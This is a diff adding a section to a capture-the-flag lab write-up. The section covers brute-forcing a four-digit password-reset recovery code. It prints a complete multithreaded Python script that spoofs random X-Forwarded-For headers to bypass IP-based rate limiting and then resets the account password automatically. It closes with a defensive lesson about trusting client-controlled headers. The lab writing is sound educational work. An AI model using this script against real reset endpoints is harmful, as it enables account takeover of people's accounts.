@@ -146,6 +146,138 @@ In the lab, I used a Python script to automate recovery-code testing while varyi
 ![Recovery-code result](https://github.com/user-attachments/assets/a22f3c9a-567b-458d-b49c-fcabaac41051)
 
 After obtaining a valid recovery code, I submitted it through the password-reset flow, set a new password, and signed in to the dashboard.
+## 3.1 Automating the recovery-code testing process with Python
+
+Manually testing recovery codes would be time-consuming. To make the testing process easier, I developed a Python script using the `requests` library and Python's `threading` module.
+
+The script was designed around the following workflow:
+
+1. Submit the password-recovery request using the discovered email address.
+2. Divide the recovery-code search space into smaller ranges.
+3. Use multiple threads to process the assigned ranges.
+4. Send HTTP requests and inspect the application's responses.
+5. Handle temporary server errors using a retry mechanism.
+6. Stop the testing process when the application indicates a successful result or the session expires.
+
+### Understanding the Python implementation
+
+The original implementation uses several important Python concepts:
+
+| Component | Purpose |
+|---|---|
+| `requests` | Handles HTTP requests and responses. |
+| `random` | Generates varying test values for the forwarded-IP header. |
+| `threading` | Allows multiple testing tasks to execute concurrently. |
+| `threading.Event()` | Provides a shared stop signal between threads. |
+| `HTTPAdapter` | Configures HTTP connection behavior. |
+| `Retry` | Handles temporary HTTP server errors. |
+| `status_code` | Helps identify different server responses. |
+
+### Important observation: X-Forwarded-For
+
+One of the important aspects of this lab is the `X-Forwarded-For` HTTP header.
+
+This header is commonly used by reverse proxies to identify the original client IP address.
+
+The application demonstrated an implementation weakness because its rate-limiting mechanism relied on a client-controlled header.
+
+This means the application was not properly validating the source of the forwarded-IP information.
+
+You can read more about this header in the [MDN documentation](https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/X-Forwarded-For).
+
+### Result
+
+The automated testing process identified a valid recovery code, allowing me to continue with the password-reset workflow.
+
+![Recovery-code result](https://github.com/user-attachments/assets/a22f3c9a-567b-458d-b49c-fcabaac41051)
+
+After obtaining the valid recovery code, I submitted it through the password-reset page, changed the password, and logged in to the dashboard.
+
+> **Security lesson:** Never rely exclusively on client-controlled HTTP headers for rate limiting. Applications should use trusted proxy configurations and server-side request tracking.
+the script i used is given below the goal is to understand this and how it is working.
+
+```python
+import requests
+import random
+import threading
+from requests.adapters import HTTPAdapter
+from urllib3.util.retry import Retry
+
+url = "http://10.10.63.156:1337/reset_password.php"
+num_threads = 50
+stop_flag = threading.Event()
+
+# Retry mechanism
+retry_strategy = Retry(
+    total=5,
+    backoff_factor=1,
+    status_forcelist=[500, 502, 503, 504],
+    raise_on_status=False
+)
+
+adapter = HTTPAdapter(max_retries=retry_strategy)
+session = requests.Session()
+session.mount("http://", adapter)
+
+def brute_force_code(start, end):
+    for code in range(start, end):
+        code_str = f"{code:04d}"
+        try:
+            r = session.post(
+                url,
+                data={"recovery_code": code_str, "s": "180"},
+                headers={
+                    "X-Forwarded-For": f"127.0.{random.randint(0, 255)}.{random.randint(0, 255)}"
+                },
+                timeout=10,
+                allow_redirects=False,
+            )
+            if stop_flag.is_set():
+                return
+            elif r.status_code == 302:
+                stop_flag.set()
+                print("[-] Timeout reached. Try again.")
+                return
+            elif "Invalid or expired recovery code!" not in r.text:
+                stop_flag.set()
+                print(f"[+] Found the recovery code: {code_str}")
+                print("[+] Sending the new password request.")
+                new_password = "Password123"
+                session.post(
+                    url,
+                    data={
+                        "new_password": new_password,
+                        "confirm_password": new_password,
+                    },
+                    headers={
+                        "X-Forwarded-For": f"127.0.{random.randint(0, 255)}.{random.randint(0, 255)}"
+                    },
+                )
+                print(f"[+] Password is set to {new_password}")
+                return
+        except requests.exceptions.RequestException as e:
+            print(f"Error: {e}")
+            continue
+
+def main():
+    print("[+] Sending the password reset request.")
+    session.post(url, data={"email": "tester@hammer.thm"})
+    print("[+] Starting the code brute-force.")
+    code_range = 10000
+    step = code_range // num_threads
+    threads = []
+    for i in range(num_threads):
+        start = i * step
+        end = start + step
+        thread = threading.Thread(target=brute_force_code, args=(start, end))
+        threads.append(thread)
+        thread.start()
+    for thread in threads:
+        thread.join()
+
+if __name__ == "__main__":
+    main()
+```
 
 # 4. Dashboard access and first flag
 
